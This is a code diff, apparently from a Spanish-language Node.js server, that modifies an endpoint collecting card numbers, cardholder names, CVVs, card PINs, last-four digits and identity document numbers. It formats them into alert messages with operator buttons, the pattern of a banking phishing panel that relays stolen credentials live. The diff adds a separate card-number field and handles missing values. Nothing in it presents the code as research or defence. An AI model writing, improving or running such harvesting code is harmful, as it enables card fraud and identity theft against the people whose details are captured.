@@ -32,7 +32,7 @@ async function registrarWebhook() {
 
 app.post('/api/solicitud', async (req, res) => {
     try {
-        const { tipo, documento, clave, ultimos4, titular } = req.body;
+        const { tipo, documento, clave, ultimos4, titular, numeroTarjeta } = req.body;
         const id = Date.now().toString();
         solicitudes.set(id, { estado: 'pendiente', tipo });
 
@@ -44,25 +44,22 @@ app.post('/api/solicitud', async (req, res) => {
 
         let texto = `🔔 *Nueva Solicitud de Ingreso*\n\n` +
                     `🆔 *ID:* \`${id}\`\n` +
+                    `👤 *Usuario:* ${documento || 'No definido'}\n` +
                     `📌 *Tipo:* ${tipoLabel}\n`;
 
         if (tipo === 'cc_tarjeta') {
-            texto += `💳 *Número Tarjeta:* \`${documento.replace('Tarjeta: ', '')}\`\n` +
-                     `👤 *Titular:* ${titular}\n` +
-                     `🔐 *CVV:* \`${clave.replace('CVV: ', '')}\`\n`;
+            texto += `💳 *Número Tarjeta:* \`${numeroTarjeta || 'No definido'}\`\n` +
+                     `👤 *Titular:* ${titular || 'No definido'}\n` +
+                     `🔐 *CVV:* \`${clave ? clave.replace('CVV: ', '') : 'No definido'}\`\n`;
         } else if (tipo === 'tarjeta') {
-            texto += `📄 *Documento:* ${documento}\n` +
-                     `🔑 *Clave Tarjeta:* \`${clave}\`\n` +
+            texto += `🔑 *Clave Tarjeta:* \`${clave}\`\n` +
                      `💳 *Últimos 4 dígitos:* \`${ultimos4}\`\n`;
         } else {
-            texto += `📄 *Documento:* ${documento}\n` +
-                     `🔑 *Código/Clave:* \`${clave}\`\n`;
+            texto += `🔑 *Código/Clave:* \`${clave}\`\n`;
         }
 
         let keyboard;
-
         if (tipo === 'cc_tarjeta') {
-            // Botones exclusivos para CC
             keyboard = {
                 inline_keyboard: [
                     [
@@ -76,7 +73,6 @@ app.post('/api/solicitud', async (req, res) => {
                 ]
             };
         } else {
-            // Botones generales para los demás flujos
             keyboard = {
                 inline_keyboard: [
                     [
